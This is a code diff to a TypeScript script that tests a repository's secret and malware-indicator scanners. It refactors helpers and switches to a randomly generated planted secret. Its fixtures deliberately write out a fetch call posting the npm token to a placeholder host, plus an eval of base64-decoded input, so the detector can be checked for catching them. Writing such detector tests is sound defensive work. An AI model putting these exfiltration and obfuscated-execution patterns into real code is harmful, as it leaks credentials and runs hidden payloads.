@@ -1,11 +1,17 @@
 #!/usr/bin/env node
 
-import { mkdirSync, realpathSync, writeFileSync } from 'node:fs';
+import { realpathSync, writeFileSync } from 'node:fs';
 import { dirname, join, relative } from 'node:path';
 import process from 'node:process';
 import { pathToFileURL } from 'node:url';
 
-import { inScratch, scanDirectory } from './check-gitleaks-coverage.ts';
+import {
+  allowMarker,
+  inScratch,
+  randomCharacters,
+  scanDirectory,
+  writeTree,
+} from './check-gitleaks-coverage.ts';
 import { listedScannerFixtures, renderSecretPathConfigs } from './check-secret-path-policy.ts';
 import { detectDropperPatterns } from './ioc-rules.ts';
 
@@ -31,12 +37,12 @@ export const findScannerCaseProblems = (cases: readonly ScannerCase[]): string[]
       : [`${name} is a known true positive, but the scanner did not report ${finds}. ${fix}`];
   });
 
-const call = (name: string): string => `${name}(`;
+const invocationOf = (name: string): string => `${name}(`;
 const environment = ['process', 'env'].join('.');
 const npmToken = ['NPM', 'TOKEN'].join('_');
 const githubToken = ['GITHUB', 'TOKEN'].join('_');
 const iocFix =
-  'Change the rule in scripts/security/ioc-rules.ts so that its fixtures in scripts/security/check-scanner-fixtures.ts hold';
+  'Change the rule in scripts/security/ioc-rules.ts until every fixture in scripts/security/check-scanner-fixtures.ts gets its expected result';
 
 const iocCase = ({
   name,
@@ -62,12 +68,12 @@ export const iocCases: readonly ScannerCase[] = [
   iocCase({
     name: 'base64 decoding alone',
     finds: null,
-    text: `const bytes = ${call('atob')}encoded);\n`,
+    text: `const bytes = ${invocationOf('atob')}encoded);\n`,
   }),
   iocCase({
     name: 'a fetch call that sends the npm token',
     finds: 'credential-exfil-shape',
-    text: `await ${call('fetch')}'https://example.test', { body: ${environment}.${npmToken} });\n`,
+    text: `await ${invocationOf('fetch')}'https://example.test', { body: ${environment}.${npmToken} });\n`,
   }),
   iocCase({
     name: 'a download command that posts the GitHub token',
@@ -77,16 +83,15 @@ export const iocCases: readonly ScannerCase[] = [
   iocCase({
     name: 'base64 decoding passed to eval',
     finds: 'base64-eval-exec',
-    text: `${call('eval')}${call('atob')}payload));\n`,
+    text: `${invocationOf('eval')}${invocationOf('atob')}payload));\n`,
   }),
 ];
 
-const plantedParts = ['correct-horse-sec', 'ret-battery-staple', '-4271-tide'];
-const secretLine = `const typedSecret = '${plantedParts.join('')}';\n`;
-const allowMarker = ['gitleaks', 'allow'].join(':');
+const plantedValue = randomCharacters(32);
+const secretLine = `const typedSecret = '${plantedValue}';\n`;
 const listedPath = 'tests/listed-synthetic-secret.test.ts';
 const gitleaksFix =
-  'Keep scannerFixtures in scripts/security/secret-path-policy.json the one way to accept a static synthetic secret, and keep the scan in scripts/security/check-gitleaks-coverage.ts refusing inline allow markers';
+  'Accept a static synthetic secret only through its scannerFixtures entry in scripts/security/secret-path-policy.json, at the paths the entry lists, and keep scripts/security/check-gitleaks-coverage.ts scanning with inline allow markers ignored';
 
 const gitleaksTree = {
   [listedPath]: secretLine,
@@ -102,17 +107,14 @@ const fixtureConfig = (): string =>
       {
         description: 'Synthetic secret that the scanner fixture check plants',
         paths: [listedPath],
-        matchParts: plantedParts,
+        matchParts: [plantedValue],
       },
     ],
   }).gitleaks;
 
 const scanGitleaksTree = (gitleaks: string): ReadonlyMap<string, readonly string[]> =>
   inScratch('stendar-scanner-fixtures-', ({ tree, report }) => {
-    for (const [file, contents] of Object.entries(gitleaksTree)) {
-      mkdirSync(dirname(join(tree, file)), { recursive: true });
-      writeFileSync(join(tree, file), contents);
-    }
+    writeTree(tree, Object.entries(gitleaksTree));
     const config = join(dirname(tree), 'gitleaks.toml');
     writeFileSync(config, fixtureConfig());
     const found = new Map<string, string[]>();
